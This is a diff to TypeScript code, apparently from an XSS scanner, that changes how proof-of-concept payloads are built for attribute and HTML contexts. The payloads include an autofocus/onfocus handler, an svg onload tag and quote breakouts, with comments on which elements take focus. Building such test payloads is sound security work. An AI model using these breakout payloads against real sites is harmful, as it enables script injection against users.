@@ -827,22 +827,24 @@ function jsSinkAssessment(context: string, chars: string[]): string {
 
 // A handler that needs no click: the tabindex makes any element take the focus, and the last
 // attribute takes in what follows the value.
-const FOCUS_HANDLER = "tabindex=1 autofocus onfocus=alert(1) x=";
+const FOCUS_HANDLER = "tabindex=1 autofocus onfocus=alert(1)";
+const NEW_TAG = "<svg/onload=alert(1)>";
 
 function quotedBreakoutPayload(quote: string): string {
-  return `${quote} ${FOCUS_HANDLER}${quote}`;
+  return `${quote} ${FOCUS_HANDLER} x=${quote}`;
 }
 
 function canOpenTag(chars: string[]): boolean {
   return chars.includes(GREATER_THAN) && hasLtChar(chars);
 }
 
-// A new tag, written without a space, before a handler: it runs whatever the element.
+// The handler and a new tag, where both can be sent: a <meta> or <link> takes no focus, and a
+// new tag is text after an <iframe> and dropped in a <frameset>.
 function unquotedBreakoutPayload(chars: string[]): string | undefined {
-  if (canOpenTag(chars)) {
-    return `x><svg/onload=alert(1)>`;
+  if (!chars.includes(SPACE)) {
+    return canOpenTag(chars) ? `x>${NEW_TAG}` : undefined;
   }
-  return chars.includes(SPACE) ? `x ${FOCUS_HANDLER}` : undefined;
+  return canOpenTag(chars) ? `x ${FOCUS_HANDLER}>${NEW_TAG}` : `x ${FOCUS_HANDLER} x=`;
 }
 
 function htmlSinkPayload(context: string, chars: string[]): string | undefined {
@@ -1286,13 +1288,13 @@ function attributeEndPayload(input: ReflectionInput): PayloadMatch | undefined {
   };
 }
 
-// A new tag where one can be opened: it runs whatever the element, and a <meta> takes no focus.
+// With a new tag where one can be opened (see unquotedBreakoutPayload).
 function quotedAttributePayload(context: string, chars: string[]): string | undefined {
   if (!hasQuoteChar(chars)) {
     return undefined;
   }
   const quote = breakingQuote(context, chars);
-  return canOpenTag(chars) ? `${quote}><img src=x onerror=alert(1)>` : quotedBreakoutPayload(quote);
+  return canOpenTag(chars) ? `${quote} ${FOCUS_HANDLER}>${NEW_TAG}` : quotedBreakoutPayload(quote);
 }
 
 function attributePayload({
